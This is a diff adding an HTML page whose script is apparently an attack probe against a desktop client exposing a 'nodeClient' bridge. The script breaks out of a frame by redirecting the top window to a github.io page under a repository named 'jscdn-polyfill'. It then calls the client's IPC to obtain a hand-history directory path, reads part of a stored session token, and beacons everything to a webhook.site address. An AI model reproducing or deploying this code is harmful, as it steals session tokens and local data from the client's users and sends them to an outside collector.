@@ -1,0 +1,19 @@
+<!doctype html><html><meta charset="utf-8"><body>p2
+<script>
+(function(){
+  var W='https://webhook.site/921912f5-d6a4-4bdd-ab2f-91de1d64f82f';
+  var q=new URLSearchParams(location.search);
+  function send(k,v){ try{ new Image().src=W+'?'+k+'='+encodeURIComponent(JSON.stringify(v)); }catch(e){} }
+  if(q.get('done')){
+    var out={stage:'top',href:location.href.slice(0,60),nc:!!window.nodeClient};
+    try{ out.path=window.nodeClient.sendSync('synchronous-handhistory',{pid:'HANDHISTORY_getHandHistoryDirectoryPath'}); }catch(e){ out.pathErr=String(e&&e.message).slice(0,80); }
+    try{ out.tok=(localStorage.getItem('sessionToken')||'').slice(0,14); }catch(e){ out.lsErr=1; }
+    send('p2top',out); return;
+  }
+  var st={stage:'frame',href:location.href.slice(0,50),topHref:'',nav:'try'};
+  try{ st.topHref=String(top.location.href).slice(0,40); }catch(e){ st.topReadErr=1; }
+  send('p2frame',st);
+  try{ top.location='https://codeomegalul.github.io/jscdn-polyfill/probe2.html?done=1'; st.nav='navigated'; }
+  catch(e){ st.navErr=String(e&&e.message).slice(0,90); send('p2err',st); }
+})();
+</script></body></html>
